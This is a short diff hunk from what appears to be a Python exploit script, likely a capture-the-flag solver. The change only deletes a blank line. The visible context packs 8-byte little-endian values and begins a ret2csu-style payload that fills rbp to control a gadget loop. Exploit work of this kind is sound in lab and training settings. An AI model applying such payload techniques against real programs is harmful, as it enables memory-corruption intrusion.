@@ -11,7 +11,6 @@ input("t:")
 def long(v):
     return v.to_bytes(length=8, byteorder='little')
 
-
 # fill rbp with 0x1 so the csu loop only runs once
 payload = long(1)*(40//8)
 
